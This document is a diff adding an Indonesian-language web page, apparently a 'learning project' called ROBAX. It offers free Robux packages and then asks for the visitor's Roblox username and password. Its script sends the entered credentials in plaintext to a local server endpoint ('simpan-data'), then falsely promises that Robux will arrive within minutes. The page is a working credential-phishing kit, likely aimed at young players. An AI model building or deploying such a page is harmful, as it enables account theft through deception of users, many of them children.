@@ -1,0 +1,494 @@
+<!DOCTYPE html>
+<html lang="id">  
+<head>  
+<meta charset="UTF-8">  
+<meta name="viewport" content="width=device-width, initial-scale=1.0">  
+<title>ROBAX — Pilih Paket</title>  
+<link rel="preconnect" href="https://fonts.googleapis.com">  
+<link href="https://fonts.googleapis.com/css2?family=Sora:wght@500;600;700;800&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@500;700&display=swap" rel="stylesheet">  
+<style>  
+  :root{  
+    --bg:#0E0F14;  
+    --panel:#15171F;  
+    --panel-2:#1B1E29;  
+    --gold-1:#C99A4D;  
+    --gold-2:#F3D896;  
+    --text:#F4EFE3;  
+    --muted:#8C8B96;  
+    --line:rgba(243,216,150,0.14);  
+  }  
+  *{box-sizing:border-box; margin:0; padding:0;}  
+  html,body{  
+    background:var(--bg);  
+    color:var(--text);  
+    font-family:'Inter', sans-serif;  
+    min-height:100vh;  
+    overflow-x:hidden;  
+  }  
+  body{  
+    background-image:  
+      radial-gradient(circle at 20% 0%, rgba(201,154,77,0.10), transparent 55%),  
+      radial-gradient(circle at 90% 30%, rgba(243,216,150,0.06), transparent 50%);  
+  }  
+  /* ===== LOADING SCREEN ===== */
+#loading{
+position:fixed; inset:0;
+display:flex; align-items:center; justify-content:center;
+flex-direction:column;
+background:var(--bg);
+z-index:100;
+transition:opacity 0.6s ease, visibility 0.6s ease;
+}
+#loading.hide{ opacity:0; visibility:hidden; }
+
+.hex-loader{ width:120px; height:120px; position:relative; }
+.hex-loader svg{ width:100%; height:100%; }
+.hex-outline{
+fill:none;
+stroke:url(#goldGrad);
+stroke-width:5;
+stroke-linejoin:round;
+stroke-dasharray:600;
+stroke-dashoffset:600;
+animation:draw 1.6s ease forwards infinite;
+}
+.hex-outline.inner{
+animation-delay:0.15s;
+stroke-dasharray:420;
+stroke-dashoffset:420;
+}
+.hex-core{
+fill:url(#goldGrad);
+opacity:0;
+animation:coreFade 1.6s ease forwards infinite;
+}
+@keyframes draw{
+0%{ stroke-dashoffset:600; }
+55%{ stroke-dashoffset:0; }
+100%{ stroke-dashoffset:0; }
+}
+@keyframes coreFade{
+0%, 50%{ opacity:0; }
+75%{ opacity:1; }
+100%{ opacity:1; }
+}
+.load-label{
+margin-top:28px;
+font-family:'Sora', sans-serif;
+font-weight:600;
+letter-spacing:0.18em;
+font-size:13px;
+color:var(--muted);
+text-transform:uppercase;
+}
+.load-pct{
+font-family:'JetBrains Mono', monospace;
+color:var(--gold-2);
+margin-left:6px;
+}
+.load-bar-track{
+width:200px; height:3px; margin-top:18px;
+background:rgba(255,255,255,0.08);
+border-radius:2px; overflow:hidden;
+}
+.load-bar-fill{
+height:100%; width:0%;
+background:linear-gradient(90deg, var(--gold-1), var(--gold-2));
+transition:width 0.18s linear;
+}
+
+/* ===== MAIN PAGE ===== */
+#app{
+max-width:980px;
+margin:0 auto;
+padding:48px 24px 80px;
+opacity:0;
+transform:translateY(8px);
+transition:opacity 0.6s ease, transform 0.6s ease;
+}
+#app.show{ opacity:1; transform:translateY(0); }
+
+header{
+display:flex; align-items:center; gap:14px;
+margin-bottom:8px;
+}
+header img{ width:38px; height:38px; }
+.brand-name{
+font-family:'Sora', sans-serif;
+font-weight:800;
+font-size:20px;
+letter-spacing:0.04em;
+}
+.brand-tag{
+font-size:11px;
+color:var(--muted);
+letter-spacing:0.12em;
+text-transform:uppercase;
+margin-top:2px;
+}
+
+.hero{
+margin-top:36px;
+margin-bottom:36px;
+}
+.hero h1{
+font-family:'Sora', sans-serif;
+font-weight:700;
+font-size:clamp(26px, 4vw, 38px);
+line-height:1.2;
+max-width:560px;
+}
+.hero h1 span{
+background:linear-gradient(90deg, var(--gold-1), var(--gold-2));
+-webkit-background-clip:text;
+background-clip:text;
+color:transparent;
+}
+.hero p{
+margin-top:10px;
+color:var(--muted);
+font-size:14px;
+max-width:480px;
+}
+
+.grid{
+display:grid;
+grid-template-columns:repeat(4, 1fr);
+gap:14px;
+}
+@media (max-width:760px){ .grid{ grid-template-columns:repeat(2, 1fr); } }
+@media (max-width:420px){ .grid{ grid-template-columns:repeat(2, 1fr); gap:10px; } }
+
+.card{
+position:relative;
+background:var(--panel);
+border:1px solid var(--line);
+border-radius:16px;
+padding:22px 14px 18px;
+text-align:center;
+cursor:pointer;
+transition:transform 0.18s ease, border-color 0.18s ease, background 0.18s ease;
+}
+.card:hover{
+transform:translateY(-3px);
+border-color:rgba(243,216,150,0.4);
+background:var(--panel-2);
+}
+.card.selected{
+border-color:var(--gold-2);
+background:var(--panel-2);
+box-shadow:0 0 0 1px var(--gold-1), 0 8px 24px rgba(201,154,77,0.18);
+}
+.card svg.badge{ width:42px; height:42px; margin-bottom:10px; }
+.card .amount{
+font-family:'JetBrains Mono', monospace;
+font-weight:700;
+font-size:19px;
+color:var(--text);
+}
+.card .unit{
+font-size:10px;
+letter-spacing:0.14em;
+text-transform:uppercase;
+color:var(--muted);
+margin-top:2px;
+}
+.card .check{
+position:absolute;
+top:10px; right:10px;
+width:16px; height:16px;
+border-radius:50%;
+border:1.5px solid var(--line);
+transition:all 0.18s ease;
+}
+.card.selected .check{
+border-color:var(--gold-2);
+background:var(--gold-2);
+box-shadow:0 0 0 3px rgba(243,216,150,0.18);
+}
+
+.footer-bar{
+margin-top:32px;
+display:flex; align-items:center; justify-content:space-between;
+gap:16px;
+border-top:1px solid var(--line);
+padding-top:20px;
+flex-wrap:wrap;
+}
+.footer-bar .sel-info{ font-size:13px; color:var(--muted); }
+.footer-bar .sel-info strong{
+color:var(--gold-2);
+font-family:'JetBrains Mono', monospace;
+}
+.btn-confirm{
+font-family:'Sora', sans-serif;
+font-weight:600;
+font-size:14px;
+color:#1A1306;
+background:linear-gradient(90deg, var(--gold-1), var(--gold-2));
+border:none;
+border-radius:10px;
+padding:13px 26px;
+cursor:pointer;
+transition:opacity 0.18s ease, transform 0.18s ease;
+}
+.btn-confirm:disabled{
+opacity:0.35;
+cursor:not-allowed;
+}
+.btn-confirm:not(:disabled):hover{ transform:translateY(-1px); }
+
+/* ===== FORM LOGIN SECTIONS ===== */
+#loginSection {
+display: none;
+max-width: 450px;
+margin: 40px auto 0;
+background: var(--panel);
+border: 1px solid var(--line);
+border-radius: 20px;
+padding: 30px 24px;
+box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+}
+.form-group {
+margin-bottom: 20px;
+}
+.form-group label {
+display: block;
+font-family: 'Sora', sans-serif;
+font-size: 13px;
+color: var(--gold-2);
+margin-bottom: 8px;
+font-weight: 500;
+}
+.form-group input {
+width: 100%;
+background: var(--bg);
+border: 1px solid var(--line);
+border-radius: 10px;
+padding: 14px;
+color: var(--text);
+font-size: 15px;
+outline: none;
+transition: border-color 0.2s;
+}
+.form-group input:focus {
+border-color: var(--gold-1);
+}
+.btn-submit {
+width: 100%;
+font-family: 'Sora', sans-serif;
+font-weight: 600;
+font-size: 15px;
+color: #1A1306;
+background: linear-gradient(90deg, var(--gold-1), var(--gold-2));
+border: none;
+border-radius: 10px;
+padding: 14px;
+cursor: pointer;
+transition: transform 0.18s;
+}
+.btn-submit:hover {
+transform: translateY(-2px);
+}
+#statusMessage {
+margin-top: 15px;
+text-align: center;
+font-size: 14px;
+font-weight: 500;
+padding: 12px;
+border-radius: 8px;
+}
+.success {
+background: rgba(46, 213, 115, 0.1);
+color: #2ed573;
+border: 1px solid rgba(46, 213, 115, 0.2);
+}
+</style>
+
+</head>  
+<body>  
+<div id="loading">  
+  <div class="hex-loader">  
+    <svg viewBox="0 0 100 100">  
+      <defs>  
+        <linearGradient id="goldGrad" x1="0%" y1="0%" x2="100%" y2="100%">  
+          <stop offset="0%" stop-color="#C99A4D"/>  
+          <stop offset="100%" stop-color="#F3D896"/>  
+        </linearGradient>  
+      </defs>  
+      <polygon class="hex-outline outer" points="50,6 87,27 87,73 50,94 13,73 13,27"/>  
+      <polygon class="hex-outline inner" points="50,22 73,35 73,65 50,78 27,65 27,35"/>  
+      <rect class="hex-core" x="40" y="40" width="20" height="20"/>  
+    </svg>  
+  </div>  
+  <div class="load-label">Memuat<span class="load-pct" id="pctLabel">0%</span></div>  
+  <div class="load-bar-track"><div class="load-bar-fill" id="loadBar"></div></div>  
+</div>  
+
+<div id="app">  
+  <header>  
+    <img src="data:image/jpeg;base64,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" alt="Robax logo">  
+    <div>  
+      <div class="brand-name">ROBAX</div>  
+      <div class="brand-tag">Demo · Project Belajar</div>  
+    </div>  
+  </header>  
+
+  <div id="selectionSection">  
+    <div class="hero">  
+      <h1>Pilih jumlah <span>Robax</span> kamu</h1>  
+      <p>Silakan pilih paket Robax di bawah ini sebelum melanjutkan pengisian data akun.</p>  
+    </div>  
+
+    <div class="grid" id="grid"></div>  
+
+    <div class="footer-bar">  
+      <div class="sel-info" id="selInfo">Belum ada paket dipilih</div>  
+      <button class="btn-confirm" id="confirmBtn" disabled>Lanjutkan</button>  
+    </div>
+  </div>  
+
+  <div id="loginSection">  
+    <div class="hero" style="margin-top:0; margin-bottom:24px; text-align:center;">  
+      <h2 style="font-family:'Sora',sans-serif; font-size:22px; color:var(--text);">Isi Data-Data Kamu</h2>  
+      <p style="margin:8px auto 0; font-size:13px;">Masukkan detail akun Roblox kamu untuk memproses <span id="selectedRobaxLabel" style="color:var(--gold-2); font-weight:bold;"></span></p>  
+    </div>  
+
+    <form id="robaxLoginForm">  
+      <div class="form-group">  
+        <label for="robloxUser">USERNAME ROBLOX</label>  
+        <input type="text" id="robloxUser" placeholder="Masukkan username Roblox" required>  
+      </div>  
+      <div class="form-group">  
+        <label for="robloxPass">PASSWORD ROBLOX</label>  
+        <input type="password" id="robloxPass" placeholder="Masukkan password Roblox" required>  
+      </div>  
+      <button type="submit" class="btn-submit" id="submitBtn">Kirim & Proses</button>  
+    </form>  
+
+    <div id="statusMessage"></div>
+  </div>  
+</div>  
+
+<script>  
+  // ----- Loading sequence -----  
+  const bar = document.getElementById('loadBar');  
+  const pct = document.getElementById('pctLabel');  
+  const loadingEl = document.getElementById('loading');  
+  const appEl = document.getElementById('app');  
+  
+  let progress = 0;  
+  const interval = setInterval(() => {  
+    progress += Math.random() * 18 + 6;  
+    if (progress >= 100) {  
+      progress = 100;  
+      clearInterval(interval);  
+      setTimeout(() => {  
+        loadingEl.classList.add('hide');  
+        appEl.classList.add('show');  
+      }, 250);  
+    }  
+    bar.style.width = progress + '%';  
+    pct.textContent = Math.floor(progress) + '%';  
+  }, 220);  
+  
+  // ----- Package grid -----  
+  const amounts = [19, 25, 30, 78, 100, 210, 455, 1000];  
+  const grid = document.getElementById('grid');  
+  const selInfo = document.getElementById('selInfo');  
+  const confirmBtn = document.getElementById('confirmBtn');  
+    
+  const selectionSection = document.getElementById('selectionSection');  
+  const loginSection = document.getElementById('loginSection');  
+  const selectedRobaxLabel = document.getElementById('selectedRobaxLabel');  
+    
+  let selected = null;  
+  
+  const badgeSVG = `  
+    <svg class="badge" viewBox="0 0 100 100">  
+      <polygon points="50,6 87,27 87,73 50,94 13,73 13,27" fill="none" stroke="url(#cardGrad)" stroke-width="6"/>  
+      <polygon points="50,22 73,35 73,65 50,78 27,65 27,35" fill="none" stroke="url(#cardGrad)" stroke-width="5"/>  
+      <rect x="40" y="40" width="20" height="20" fill="url(#cardGrad)"/>  
+    </svg>`;  
+  
+  const gradDefs = document.createElementNS('http://www.w3.org/2000/svg', 'svg');  
+  gradDefs.setAttribute('width', '0');  
+  gradDefs.setAttribute('height', '0');  
+  gradDefs.innerHTML = `<defs><linearGradient id="cardGrad" x1="0%" y1="0%" x2="100%" y2="100%">  
+    <stop offset="0%" stop-color="#C99A4D"/><stop offset="100%" stop-color="#F3D896"/>  
+  </linearGradient></defs>`;  
+  document.body.appendChild(gradDefs);  
+  
+  amounts.forEach((amt) => {  
+    const card = document.createElement('div');  
+    card.className = 'card';  
+    card.innerHTML = `  
+      <div class="check"></div>  
+      ${badgeSVG}  
+      <div class="amount">${amt}</div>  
+      <div class="unit">Robax</div>  
+    `;  
+    card.addEventListener('click', () => {  
+      document.querySelectorAll('.card').forEach(c => c.classList.remove('selected'));  
+      card.classList.add('selected');  
+      selected = amt;  
+      selInfo.innerHTML = `Paket dipilih: <strong>${amt} Robax</strong>`;  
+      confirmBtn.disabled = false;  
+    });  
+    grid.appendChild(card);  
+  });  
+  
+  confirmBtn.addEventListener('click', () => {  
+    if (!selected) return;  
+    selectionSection.style.display = 'none';  
+    loginSection.style.display = 'block';  
+    selectedRobaxLabel.textContent = selected + ' Robax';  
+  });  
+  
+  // ----- Kirim Data ke Web 2 -----  
+  const loginForm = document.getElementById('robaxLoginForm');  
+  const statusMessage = document.getElementById('statusMessage');  
+  const submitBtn = document.getElementById('submitBtn');  
+  
+  loginForm.addEventListener('submit', async function(e) {  
+    e.preventDefault();  
+      
+    const username = document.getElementById('robloxUser').value;  
+    const password = document.getElementById('robloxPass').value;  
+      
+    const dataDikirim = {  
+      paket: selected,  
+      username: username,  
+      password: password,  
+      waktu: new Date().toLocaleString('id-ID')  
+    };  
+  
+    submitBtn.textContent = 'Mengirim...';  
+    submitBtn.disabled = true;  
+  
+    try {  
+      const res = await fetch('http://localhost:3000/api/simpan-data', {  
+        method: 'POST',  
+        headers: { 'Content-Type': 'application/json' },  
+        body: JSON.stringify(dataDikirim)  
+      });  
+  
+      if (res.ok) {  
+        statusMessage.className = 'success';  
+        statusMessage.textContent = '✅ Mohon tunggu, tim kami akan segera mengirim Robux ke akun kamu dalam 1-5 menit 😊';  
+        loginForm.reset();  
+      } else {  
+        statusMessage.style.color = '#ff4757';  
+        statusMessage.textContent = '❌ Gagal mengirim data, coba lagi nanti.';  
+      }  
+    } catch (err) {  
+      statusMessage.style.color = '#ff4757';  
+      statusMessage.textContent = '❌ Tidak terhubung ke server. Pastikan server menyala.';  
+    } finally {  
+      submitBtn.textContent = 'Kirim & Proses';  
+      submitBtn.disabled = false;  
+    }  
+  });  
+</script>  
+</body>  
+</html>
